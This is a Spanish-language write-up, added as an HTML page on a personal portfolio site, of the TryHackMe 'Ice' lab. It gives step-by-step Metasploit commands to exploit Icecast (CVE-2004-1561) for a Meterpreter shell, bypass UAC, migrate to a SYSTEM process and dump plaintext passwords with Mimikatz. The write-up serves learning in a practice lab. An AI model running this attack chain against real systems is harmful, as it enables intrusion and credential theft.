@@ -1,0 +1,376 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Ice - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Ice - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Ice - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      30/03/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Windows
+        </span>
+      
+        <span class="badge bg-secondary">
+          Metasploit
+        </span>
+      
+        <span class="badge bg-secondary">
+          CVE-2004-1561
+        </span>
+      
+        <span class="badge bg-secondary">
+          RCE
+        </span>
+      
+        <span class="badge bg-secondary">
+          Icecast
+        </span>
+      
+        <span class="badge bg-secondary">
+          Buffer-Overflow
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-ice/ice_logo.png" alt="Logo Máquina Ice" /></p>
+
+<p>Para resolver Ice realizamos un reconocimiento inicial para identificar los servicios expuestos, detectando Icecast en el puerto 8000. Tras confirmar que el servicio es vulnerable, utilizamos Metasploit para obtener acceso al sistema y posteriormente escalar privilegios hasta <code class="language-plaintext highlighter-rouge">NT AUTHORITY\\SYSTEM</code>, extrayendo credenciales con <strong><em>Mimikatz</em></strong>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sV</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos, el más destacable es el puerto 8000.</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos, vamos a indagar más sobre el puerto 8000, ya que es la vía más probable para comprometer la máquina. Para ello, con Nmap ejecutamos una serie de scripts con las categorías <strong><em>“vuln”</em></strong> y <strong><em>“safe”</em></strong>, para que nos reporte si hay una vulnerabilidad típica.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p</span> 8000 <span class="nt">--script</span> <span class="s2">"vuln and safe"</span> <span class="nt">--min-rate</span> 5000 &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/scanVulnsPorts.png" alt="Escaneo vulns Nmap" /></p>
+
+<p>Nos ha reportado que no es vulnerable a ninguna vulnerabilidad típica. Investigando un poco, nos dice que es un servicio <strong><em>Icecast streaming media server</em></strong>: “Icecast es un servidor de streaming multimedia libre y de código abierto, especializado en la transmisión de audio (y video) en vivo a través de internet. Permite a usuarios y emisoras de radio online distribuir contenido en varios formatos (OGG, mp3,etc.), funcionando como el puente entre la fuente emisora y los receptores.”</p>
+
+<p>Si accedemos a la siguiente url podremos ver la versión de Icecast para más tarde poder investigar si dicha versión tiene vulnerabilidades.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;:8000/status.xsl
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/versionIcecast.png" alt="Version Icecast" /></p>
+
+<p>La versión de Icecast es la 2.x. En el siguiente apartado explotaremos dicho servicio.</p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>La versión de Icecast es la 2.x, y al hacer una pequeña investigación de dicha versión, podemos llegar a la conclusión de que existe una vulnerabilidad con dicho CVE:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>https://www.cvedetails.com/cve/CVE-2004-1561/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/cveIcecast.png" alt="CVE Icecast" /></p>
+
+<p>Podemos vulnerarlo mediante la herramienta Metasploit, primero vamos a acceder a ella:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>msfconsole
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/metasploit.png" alt="Metasploit" /></p>
+
+<p>Seleccionamos el módulo llamado <code class="language-plaintext highlighter-rouge">"exploit/windows/http/icecast_header"</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>search <span class="nb">type</span>:exploit icecast
+
+use 0
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/searchMetasploit.png" alt="Search Metasploit" /></p>
+
+<p>Este es el módulo que nos va a permitir entablar una sesión Meterpreter explotando dicha vulnerabilidad (Icecast 2.x). Para ello, hay que configurar las opciones del módulo para que funcione correctamente.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">set </span>RHOSTS &lt;IP Victima&gt;
+<span class="nb">set </span>LHOST &lt;IP atacante&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/configureModule.png" alt="Configure Module Metasploit" /></p>
+
+<p>Para que funcione correctamente, debereis de indicar vuestras IPs tanto de la máquina víctima como de vuestra máquina atacante. Deberia de tener una configuración parecida a esta.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>options
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/optionsModule.png" alt="Options Module Metasploit" /></p>
+
+<p>Una vez ya configurado, solo debemos de lanzar el módulo Metasploit y nos debería establecer dicha sesión Meterpreter.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>run
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/runModule.png" alt="Run Module Metasploit" /></p>
+
+<p>Como podemos ver, se ha establecido dicha sesión Meterpreter desde la máquina víctima hacia nuestra máquina atacante. Si hacemos <code class="language-plaintext highlighter-rouge">getuid</code>, vemos que somos el usuario <code class="language-plaintext highlighter-rouge">Dark-PC\Dark</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>getuid
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/userDarkMetasploit.png" alt="Run Module Metasploit" /></p>
+
+<p>Al ser el usuario <code class="language-plaintext highlighter-rouge">Dark</code>, solo podemos ejecutar o realizar acciones que el propio usuario nos permite en la máquina víctima, es decir, no tenemos todavía permisos de Administrador y no podemos hacer casi nada.</p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos solo los permisos del usuario <code class="language-plaintext highlighter-rouge">Dark</code>, podemos comprobar que vulnerabilidades de escalada de privilegios podemos realizar. Para ello, primero debemos de poner en background la sesión con el usuario Dark, ya que es necesario para el módulo una sesión en la máquina víctima.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>background
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/backgroundSessionMetasploit.png" alt="Run Module Metasploit" /></p>
+
+<p>Ahora, vamos a utilizar el siguiente módulo llamado <code class="language-plaintext highlighter-rouge">post/multi/recon/local_exploit_suggester</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>search suggester
+
+use 0
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/searchModuleSuggester.png" alt="Run Module Metasploit" /></p>
+
+<p>Una vez más, configuramos el módulo especificandole la sesión de meterpreter que hemos establecido anteriormente con el usuario <code class="language-plaintext highlighter-rouge">Dark</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">set </span>session &lt;ID sesión Dark&gt;
+
+options
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/configureModuleSuggester.png" alt="Run Module Metasploit" /></p>
+
+<p>Ejecutemos el módulo <strong>Suggester</strong> para que nos reporte diferentes vulnerabilidades (módulos) que podemos utilizar. Nos ha reportado varias vulnerabilidades, entre ellas la más destacable sería <code class="language-plaintext highlighter-rouge">exploit/windows/local/bypassuac_eventvwr</code>. Vamos a utilizar dicho módulo para escalar privilegios o cambiar de usuario con mayores permisos.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>run
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/runModuleSuggester.png" alt="Run Module Metasploit" /></p>
+
+<p>Utilizaremos dicho módulo <code class="language-plaintext highlighter-rouge">exploit/windows/local/bypassuac_eventvwr</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>use exploit/windows/local/bypassuac_eventvwr
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/useModuleByPassUAC.png" alt="Run Module Metasploit" /></p>
+
+<p>Configuramos dicho módulo para que pueda realizar dicha escalada de privilegios.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">set </span>session &lt;ID sesión Dark&gt;
+<span class="nb">set </span>LHOST &lt;IP atacante&gt;
+
+options
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/configureModuleByPassUAC.png" alt="Run Module Metasploit" /></p>
+
+<p>Ejecutamos el módulo <code class="language-plaintext highlighter-rouge">exploit/windows/local/bypassuac_eventvwr</code> y comprobamos que privilegios nos ha dado dicha vulnerabilidad.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>run
+
+getprivs
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/runModuleByPassUAC-Privs.png" alt="Run Module Metasploit" /></p>
+
+<p>El privilegio mas destacable sería <code class="language-plaintext highlighter-rouge">SeTakeOwnershipPrivilege</code>, este privilegio facilita el acceso a credenciales sensibles del sistema, lo que permite su extracción mediante herramientas como Mimikatz, que más tarde realizaremos. Primero de todo, vamos a elevar nuestros privilegios. Para ello, debemos de migrar a un proceso que tenga privilegios de Administrador, como <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>. Si hacemos <code class="language-plaintext highlighter-rouge">ps</code>, podemos ver los diferentes procesos que podemos migrar, y uno de ellos es <code class="language-plaintext highlighter-rouge">spoolsv.exe</code> (servicio de cola de impresión) que tiene dichos privilegios de Administrador.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ps
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/processMetasploit.png" alt="Run Module Metasploit" /></p>
+
+<p>Migramos a dicho proceso con la ayuda de la sesión Meterpreter. Una vez migrado a dicho proceso, podemos ver que tenemos privilegios de <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>migrate <span class="nt">-N</span> spoolsv.exe
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/migrateProcessMetasploit.png" alt="Run Module Metasploit" /></p>
+
+<p>Con la ayuda de Mimikatz y al tener completamente los privilegios del sistema, podemos obtener las contraseñas en texto plano de los usuarios del sistema. Primero, cargamos Mimikatz en el modulo.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>load kiwi
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/loadMimikatz.png" alt="Run Module Metasploit" /></p>
+
+<p>Por último, obtenemos todas las contraseñas en texto plano con Mimikatz.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>creds_all
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-ice/credsAllMimikatz.png" alt="Run Module Metasploit" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se identificó el servicio Icecast expuesto durante la fase de reconocimiento. Tras enumerarlo, se confirmó que era vulnerable al <strong><em>CVE-2004-1561</em></strong>. Utilizando Metasploit se explotó esta vulnerabilidad para obtener acceso inicial como el usuario <code class="language-plaintext highlighter-rouge">Dark</code> y, posteriormente, se escalaron privilegios hasta <code class="language-plaintext highlighter-rouge">NT AUTHORITY\SYSTEM</code>, permitiendo extraer credenciales en texto plano mediante Mimikatz.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
